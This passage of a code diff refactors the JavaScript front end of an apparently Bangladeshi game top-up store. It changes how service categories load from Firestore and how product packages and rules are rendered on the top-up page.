+            if (hasGames && !titleEl.textContent.trim()) {
+                titleEl.textContent = 'FREE FIRE TOPUP';
+            }
+
+            if (isAdminLoggedIn) {
+                renderAdminGamesPhotoList();
+            }
+        }
+
+        renderMergedServices(null, null);
+
+        db.collection("categories").orderBy("slot").onSnapshot((categoriesSnap) => {
+            db.collection("services").onSnapshot((servicesSnap) => {
+                renderMergedServices(categoriesSnap, servicesSnap);
+            });
+        }, () => {
+            renderMergedServices(null, null);
         });
     }
 
@@ -3367,11 +3601,15 @@
     // ============================================================
     // TOPUP & PAYMENT
     // ============================================================
-    function openTopUpPage(gameId, gameName, gameImg) {
+    function openTopUpPage(gameId, gameNameArg, gameImgArg) {
+        const gameObj = gamesData[gameId] || PRESET_TOPUP_CATALOG.find(g => g.id === gameId) || {};
+        const gameName = gameNameArg || gameObj.name || "TopUp";
+        const gameImg = gameImgArg || gameObj.image || "";
+
         selectedGameId = gameId;
         selectedGameName = gameName;
         selectedProduct = null;
-        selectedGameType = gamesData[gameId]?.type || 'uid';
+        selectedGameType = gameObj.type || 'uid';
 
         selectPaymentOption('wallet');
         isDirectBuy = false;
@@ -3383,19 +3621,12 @@
 
         const playerSection = document.getElementById('player-id-section');
         playerSection.style.display = (selectedGameType === 'code') ? 'none' : 'block';
-
-        if (selectedGameType === 'code') {
-            document.getElementById('topup-sub-title').innerText = gameName + " (Instant Voucher)";
-        } else if (selectedGameType === 'auto-topup') {
-            document.getElementById('topup-sub-title').innerText = gameName + " (Auto Delivery)";
-        } else {
-            document.getElementById('topup-sub-title').innerText = gameName + " (Player ID)";
-        }
+        document.getElementById('topup-sub-title').innerText = gameObj.subtitle || "⚡ ২ সেকেন্ডে টপআপ";
 
         const rulesBox = document.getElementById('game-rules-box');
         const rulesText = document.getElementById('game-rules-text');
-        if (gamesData[gameId] && gamesData[gameId].rules) {
-            rulesText.innerHTML = gamesData[gameId].rules.replace(/\n/g, '<br>');
+        if (gameObj.rules) {
+            rulesText.innerHTML = gameObj.rules.replace(/\n/g, '<br>');
             rulesBox.style.display = 'block';
         } else {
             rulesBox.style.display = 'none';
@@ -3406,26 +3637,42 @@
         const grid = document.getElementById('products-grid');
         const loader = document.getElementById('product-loader');
         grid.innerHTML = "";
-        loader.classList.remove('hidden');
 
+        function renderProductCards(prodList) {
+            grid.innerHTML = "";
+            if (!prodList || !prodList.length) {
+                grid.innerHTML = `<div style="grid-column: span 2;text-align:center;color:#9ca3af;padding:20px;">No packages available</div>`;
+                return;
+            }
+            prodList.forEach(prod => {
+                const card = document.createElement('div');
+                card.className = "product-card";
+                card.dataset.productId = prod.id;
+                card.onclick = () => selectProduct(card, prod.name, prod.price, prod.id);
+                card.innerHTML = `
+                    <span class="name">${prod.name}</span>
+                    <span class="price">BDT ${prod.price}</span>`;
+                grid.appendChild(card);
+            });
+        }
+
+        if (Array.isArray(gameObj.products) && gameObj.products.length) {
+            loader.classList.add('hidden');
+            renderProductCards(gameObj.products);
+            return;
+        }
+
+        loader.classList.remove('hidden');
         db.collection('services').doc(gameId).collection('products').orderBy('price', 'asc').get()
             .then((snapshot) => {
                 loader.classList.add('hidden');
-                if (snapshot.empty) {
-                    grid.innerHTML = `<div style="grid-column: span 2;text-align:center;color:#9ca3af;padding:20px;">No packages available</div>`;
-                    return;
-                }
-                snapshot.forEach(doc => {
-                    const prod = doc.data();
-                    const card = document.createElement('div');
-                    card.className = "product-card";
-                    card.dataset.productId = doc.id;
-                    card.onclick = () => selectProduct(card, prod.name, prod.price, doc.id);
-                    card.innerHTML = `
-                        <span class="name">${prod.name}</span>
-                        <span class="price">৳${prod.price}</span>`;
-                    grid.appendChild(card);
-                });
+                const list = [];
+                snapshot.forEach(doc => list.push({ id: doc.id, ...doc.data() }));
+                renderProductCards(list);
+            })
+            .catch(() => {
+                loader.classList.add('hidden');
+                renderProductCards([]);
             });
     }
 
